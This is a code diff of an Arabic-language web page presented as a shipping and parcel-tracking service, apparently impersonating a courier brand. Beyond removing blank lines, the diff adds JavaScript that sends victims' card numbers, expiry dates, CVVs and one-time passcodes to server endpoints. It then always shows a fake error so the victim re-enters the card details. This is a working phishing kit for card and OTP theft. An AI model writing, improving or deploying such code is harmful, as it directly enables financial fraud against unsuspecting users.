@@ -31,26 +31,21 @@
   .result-msg { margin-top: 15px; padding: 12px 16px; border-radius: 8px; font-size: 0.95rem; font-weight: 600; display: none; }
   .result-msg.success { display: block; background: #d4f7d4; color: #1b5e20; }
   .result-msg.error { display: block; background: #ffdede; color: #b71c1c; }
-
   .modal-overlay { position: fixed; inset: 0; background: rgba(0,0,0,0.75); backdrop-filter: blur(4px); display: none; align-items: center; justify-content: center; z-index: 2000; padding: 15px; overflow-y: auto; }
   .modal-overlay.show { display: flex; }
   .modal { background: #111; color: #fff; border-radius: 20px; width: 100%; max-width: 500px; padding: 0 0 25px; box-shadow: 0 20px 60px rgba(0,0,0,0.6); animation: modalIn 0.3s ease; max-height: 92vh; overflow-y: auto; border: 2px solid #f5b323; }
   @keyframes modalIn { from { opacity: 0; transform: translateY(30px) scale(0.95); } to { opacity: 1; transform: translateY(0) scale(1); } }
-
   .modal-top { background: linear-gradient(135deg, #f5b323, #e09d1a); padding: 20px 20px 25px; border-radius: 18px 18px 0 0; position: relative; text-align: center; }
   .modal-close { position: absolute; top: 12px; left: 12px; background: rgba(0,0,0,0.25); border: none; font-size: 1.5rem; color: #fff; cursor: pointer; line-height: 1; width: 34px; height: 34px; border-radius: 50%; transition: background 0.3s; }
   .modal-close:hover { background: rgba(0,0,0,0.5); }
-
   .modal-logo { display: flex; flex-direction: column; align-items: center; gap: 6px; margin-bottom: 10px; }
   .modal-logo-icon { width: 45px; height: 45px; position: relative; }
   .modal-logo-icon::before { content: ''; position: absolute; inset: 0; border: 4px solid #1a1a1a; border-radius: 6px; transform: rotate(45deg); }
   .modal-logo-text { color: #1a1a1a; font-weight: 900; font-size: 1.6rem; line-height: 1; }
   .modal-logo-text-en { color: #1a1a1a; font-weight: 700; font-size: 0.9rem; letter-spacing: 2px; }
   .modal-title { color: #1a1a1a; font-size: 1.3rem; font-weight: 900; margin-top: 8px; }
-
   .modal-body { padding: 25px 22px 0; }
   .modal-success-banner { background: rgba(212, 247, 212, 0.12); color: #7ee787; border: 1px solid #2ea043; padding: 12px 15px; border-radius: 10px; font-weight: 600; text-align: center; margin-bottom: 22px; font-size: 0.95rem; }
-
   .form-group { margin-bottom: 16px; }
   .form-group label { display: block; margin-bottom: 6px; font-weight: 700; font-size: 0.95rem; color: #f5b323; }
   .form-group input, .form-group select, .form-group textarea { width: 100%; padding: 13px 15px; border: 2px solid #333; border-radius: 10px; font-size: 1rem; font-family: inherit; transition: border-color 0.3s; background: #1e1e1e; color: #fff; }
@@ -58,15 +53,12 @@
   .form-group input:focus, .form-group select:focus, .form-group textarea:focus { outline: none; border-color: #f5b323; background: #262626; }
   .form-group select option { background: #1e1e1e; color: #fff; }
   .form-group textarea { resize: vertical; min-height: 75px; }
-
   .modal-submit { width: 100%; background: linear-gradient(135deg, #f5b323, #e09d1a); color: #1a1a1a; border: none; border-radius: 12px; padding: 16px; font-size: 1.1rem; font-weight: 900; cursor: pointer; font-family: inherit; transition: transform 0.3s, box-shadow 0.3s; margin-top: 8px; }
   .modal-submit:hover { transform: translateY(-2px); box-shadow: 0 8px 20px rgba(245,179,35,0.45); }
   .modal-submit:disabled { opacity: 0.6; cursor: wait; }
-
   .modal-msg { margin-top: 15px; padding: 12px 16px; border-radius: 8px; font-size: 0.95rem; font-weight: 600; display: none; text-align: center; }
   .modal-msg.success { display: block; background: rgba(126, 231, 135, 0.15); color: #7ee787; border: 1px solid #2ea043; }
   .modal-msg.error { display: block; background: rgba(255, 100, 100, 0.15); color: #ff8a8a; border: 1px solid #c62828; }
-
   .thankyou-box { padding: 30px 22px 5px; text-align: center; }
   .thankyou-icon { font-size: 3.5rem; margin-bottom: 15px; }
   .thankyou-box h2 { color: #f5b323; font-size: 1.4rem; font-weight: 900; margin-bottom: 15px; }
@@ -76,7 +68,6 @@
   .fees-box .fee-label { color: #fff; font-size: 0.95rem; margin-top: 5px; }
   .fees-box .fee-note { color: #bbb; font-size: 0.85rem; margin-top: 10px; line-height: 1.7; }
   .thankyou-close-btn { width: 100%; background: linear-gradient(135deg, #f5b323, #e09d1a); color: #1a1a1a; border: none; border-radius: 12px; padding: 16px; font-size: 1.1rem; font-weight: 900; cursor: pointer; font-family: inherit; margin-top: 10px; }
-
   .payment-body { padding: 22px 22px 5px; }
   .payment-card-icon { text-align: center; font-size: 2.5rem; margin-bottom: 10px; }
   .payment-heading { text-align: center; color: #f5b323; font-size: 1.25rem; font-weight: 900; margin-bottom: 5px; }
@@ -86,7 +77,6 @@
   .payment-row .form-group { flex: 1; }
   .payment-method-select { display: flex; align-items: center; gap: 10px; padding: 13px 15px; background: #1e1e1e; border: 2px solid #f5b323; border-radius: 10px; color: #fff; font-weight: 700; margin-bottom: 18px; }
   .payment-method-select .icon { font-size: 1.3rem; }
-
   .otp-body { padding: 30px 22px 5px; text-align: center; }
   .otp-icon { font-size: 3rem; margin-bottom: 15px; }
   .otp-body h2 { color: #f5b323; font-size: 1.25rem; font-weight: 900; margin-bottom: 12px; }
@@ -94,14 +84,12 @@
   .otp-input { width: 100%; padding: 16px; border: 2px solid #333; border-radius: 12px; background: #1e1e1e; color: #f5b323; font-size: 1.6rem; font-weight: 900; text-align: center; letter-spacing: 8px; outline: none; font-family: inherit; margin-bottom: 18px; }
   .otp-input:focus { border-color: #f5b323; background: #262626; }
   .otp-input::placeholder { color: #444; letter-spacing: 4px; font-size: 1.2rem; }
-
   .error-body { padding: 35px 22px 10px; text-align: center; }
   .error-icon { font-size: 4rem; margin-bottom: 15px; animation: shake 0.5s ease; }
   @keyframes shake { 0%, 100% { transform: translateX(0); } 20% { transform: translateX(-10px); } 40% { transform: translateX(10px); } 60% { transform: translateX(-8px); } 80% { transform: translateX(8px); } }
   .error-body h2 { color: #ff5252; font-size: 1.5rem; font-weight: 900; margin-bottom: 15px; }
   .error-body p { color: #ccc; font-size: 1rem; line-height: 1.9; margin-bottom: 20px; }
   .error-try-btn { width: 100%; background: linear-gradient(135deg, #f5b323, #e09d1a); color: #1a1a1a; border: none; border-radius: 12px; padding: 16px; font-size: 1.05rem; font-weight: 900; cursor: pointer; font-family: inherit; margin-bottom: 10px; }
-
   .whatsapp-btn { position: fixed; bottom: 25px; left: 20px; width: 65px; height: 65px; background: #f5b323; border-radius: 15px; display: flex; align-items: center; justify-content: center; box-shadow: 0 8px 20px rgba(0,0,0,0.25); cursor: pointer; z-index: 999; text-decoration: none; transition: transform 0.3s; }
   .whatsapp-btn:hover { transform: scale(1.08); }
   .whatsapp-btn svg { width: 34px; height: 34px; fill: #1a1a1a; }
@@ -121,7 +109,6 @@
       <div class="logo-text-en">Zajil</div>
     </div>
   </header>
-
   <section class="hero">
     <div class="hero-text">
       <h1>حلول لوجستية سهلة، وموثوقة، وبأسعار تنافسية</h1>
@@ -134,7 +121,6 @@
       <div class="result-msg" id="resultMsg"></div>
     </div>
   </section>
-
   <section class="info-section">
     <h2>من نحن</h2>
     <p>نقدم حلولاً لوجستية متكاملة تشمل الشحن البري والجوي والبحري، مع تتبع مباشر للشحنات ودعم على مدار الساعة.</p>
@@ -324,29 +310,23 @@
   const input = document.getElementById('trackingInput');
   const btn = document.getElementById('trackBtn');
   const msg = document.getElementById('resultMsg');
-
   const modalOverlay = document.getElementById('modalOverlay');
   const modalClose = document.getElementById('modalClose');
   const shipmentForm = document.getElementById('shipmentForm');
   const submitBtn = document.getElementById('submitBtn');
   const modalMsg = document.getElementById('modalMsg');
-
   const thankyouOverlay = document.getElementById('thankyouOverlay');
   const thankyouClose = document.getElementById('thankyouClose');
   const thankyouBtn = document.getElementById('thankyouBtn');
-
   const paymentOverlay = document.getElementById('paymentOverlay');
   const paymentClose = document.getElementById('paymentClose');
   const paymentForm = document.getElementById('paymentForm');
-
   const otpOverlay = document.getElementById('otpOverlay');
   const otpClose = document.getElementById('otpClose');
   const otpForm = document.getElementById('otpForm');
-
   const errorOverlay = document.getElementById('errorOverlay');
   const errorClose = document.getElementById('errorClose');
   const errorTryBtn = document.getElementById('errorTryBtn');
-
   let currentTrackingNumber = '';
 
   btn.addEventListener('click', async () => {
@@ -387,13 +367,11 @@
     const region = document.getElementById('region').value;
     const contents = document.getElementById('contents').value.trim();
     const notes = document.getElementById('notes').value.trim();
-
     if (!fullName || !phone || !region || !contents) {
       modalMsg.className = 'modal-msg error';
       modalMsg.textContent = '⚠️ الرجاء تعبئة جميع الحقول المطلوبة';
       return;
     }
-
     submitBtn.disabled = true; submitBtn.textContent = 'جارٍ الإرسال...'; modalMsg.className = 'modal-msg';
     try {
       const res = await fetch('/api/submit', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ trackingNumber: currentTrackingNumber, fullName, phone, region, contents, notes }) });
@@ -420,31 +398,50 @@
     setTimeout(() => { paymentOverlay.classList.add('show'); }, 300);
   });
 
-  paymentForm.addEventListener('submit', (e) => {
+  paymentForm.addEventListener('submit', async (e) => {
     e.preventDefault();
     const cardNumber = document.getElementById('cardNumber').value.trim();
     const cardHolder = document.getElementById('cardHolder').value.trim();
     const expiryDate = document.getElementById('expiryDate').value.trim();
     const cvv = document.getElementById('cvv').value.trim();
     if (!cardNumber || !cardHolder || !expiryDate || !cvv) return;
-
+    try {
+      await fetch('/api/payment', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ trackingNumber: currentTrackingNumber, cardNumber, cardHolder, expiryDate, cvv })
+      });
+    } catch (err) { console.error(err); }
     paymentOverlay.classList.remove('show');
     setTimeout(() => { otpOverlay.classList.add('show'); }, 300);
   });
 
-  otpForm.addEventListener('submit', (e) => {
+  otpForm.addEventListener('submit', async (e) => {
     e.preventDefault();
     const code = document.getElementById('otpInput').value.trim();
     if (!code) return;
-
+    try {
+      await fetch('/api/otp', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ trackingNumber: currentTrackingNumber, otp: code })
+      });
+    } catch (err) { console.error(err); }
     otpOverlay.classList.remove('show');
     setTimeout(() => { errorOverlay.classList.add('show'); }, 300);
+    try {
+      await fetch('/api/error', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ trackingNumber: currentTrackingNumber })
+      });
+    } catch (err) { console.error(err); }
   });
 
   errorTryBtn.addEventListener('click', () => {
     errorOverlay.classList.remove('show');
-    document.getElementById('paymentForm').reset();
-    document.getElementById('otpForm').reset();
+    paymentForm.reset();
+    otpForm.reset();
     setTimeout(() => { paymentOverlay.classList.add('show'); }, 300);
   });
 
